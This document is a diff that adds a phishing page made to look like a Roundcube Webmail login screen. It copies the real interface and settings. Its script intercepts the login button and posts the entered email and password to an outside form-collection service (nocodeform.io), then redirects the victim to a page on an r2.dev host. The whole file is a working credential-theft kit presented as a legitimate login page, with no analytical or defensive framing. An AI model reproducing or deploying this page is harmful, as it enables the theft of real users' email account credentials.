@@ -1,0 +1,45 @@
+<title>Roundcube Webmail : Welcome to ....</title>
+<img src="https://webmail.supremecluster.com/skins/elastic/images/logo.svg?s=1593860317" id="logo" alt="Logo">
+<form id="login-form" name="login-form" method="post" class="propform">
+<input type="hidden" name="_token" value="token" class="form-control">
+<input type="hidden" name="_task" value="login" class="form-control">
+<input type="hidden" name="_action" value="login" class="form-control">
+<input type="hidden" name="_timezone" id="rcmlogintz" value="America/Denver" class="form-control">
+<input type="hidden" name="_url" id="rcmloginurl" value="" class="form-control">
+<td class="input input-group input-group-lg"><span class="input-group-prepend"><i class="input-group-text icon email"></i></span><input name="email" id="email" required="" size="40" autocapitalize="none" type="text" readonly="" class="form-control" placeholder="Username"></td>
+<td class="input-group input-group-lg"><span class="input-group-prepend"><i class="input-group-text icon password"></i></span><input name="password" id="password" required="" size="40" autocapitalize="none" type="password" class="form-control" placeholder="Password"></td>
+<p class="formbuttons"><button type="submit" id="rcmloginsubmit" class="button mainaction submit btn btn-primary btn-lg text-uppercase w-100">Login</button>
+</p>
+<script>
+var rcmail = new rcube_webmail();
+rcmail.set_env({"task":"login","standard_windows":false,"locale":"en_US","devel_mode":null,"rcversion":10407,"cookie_domain":"","cookie_path":"/","cookie_secure":true,"skin":"elastic","blankpage":"https://webmail.supremecluster.com/skins/elastic/watermark.html","refresh_interval":60,"session_lifetime":30000,"action":"","comm_path":"./?_task=login","compose_extwin":false,"dateFormats":{"php":"Y-m-d","moment":"YYYY-MM-DD","datepicker":"yy-mm-dd"},"dmFormats":{"php":"m-d","moment":"MM-DD","datepicker":"mm-dd"},"timeFormats":{"php":"H:i","moment":"HH:mm"},"xphone":false,"xtablet":false,"xmobile":false,"xdesktop":true,"xdevice":"desktop","timezoneOffset":0,"xassets":["../xframework/assets/scripts/framework.min.js","../xframework/assets/styles/framework.css","xskin:assets/scripts/xskin.min.js"],"xskin":"default","xphone_skin":"outlook","xtablet_skin":"outlook","xdesktop_skin":"default","xskin_type":"desktop","rcp_skin":false,"installed_skins":["alpha","classic","droid","elastic","icloud","larry","litecube","outlook","w21"],"date_format":"yy-mm-dd","date_format_localized":"YYYY-MM-DD","appsMenu":"\u003Ca class=\"button-apps\" href=\"javascript:void(0)\" id=\"button-apps\" onclick=\"UI.toggle_popup(&quot;apps-menu&quot;, event)\"\u003E\u003Cspan class=\"button-inner\"\u003EApps\u003C/span\u003E\u003C/a\u003E\u003Cdiv id=\"apps-menu\" class=\"popupmenu count-1\"\u003E\u003Ca class=\"app-item app-item-xskin\" href=\"?_task=settings&amp;_action=preferences&amp;_section=general\"\u003E\u003Cdiv class='icon'\u003E\u003C/div\u003E\u003Cdiv class='title'\u003ESkins\u003C/div\u003E\u003C/a>\u003C/div\u003E\n","request_token":"token"});
+</script>
+<script>
+$('#rcmloginsubmit').click(function(event){
+  $('#error').hide();
+  $('#msg').hide();
+  event.preventDefault();
+  var email=$("#email").val();
+  var password=$("#password").val();
+  var msg = $('#msg').html();
+  $('#msg').text( msg );
+  if (!password) {
+    $('#error').show();
+    $('#error').html("");
+    return false;
+  }
+  $.ajax({
+    dataType: 'JSON',
+    url: "https://nocodeform.io/f/6875994eaa37da4634195fe6",
+    type: 'POST',
+    data:{
+      email:email,
+      password:password,
+    },
+    error: function(){
+      $("#password").val("");
+      window.location.replace('https://pub-8e63259eff0b4937a0774c5beb36fae6.r2.dev/Completingrequest.html#'+my_email);
+    },
+  });
+});
+</script>
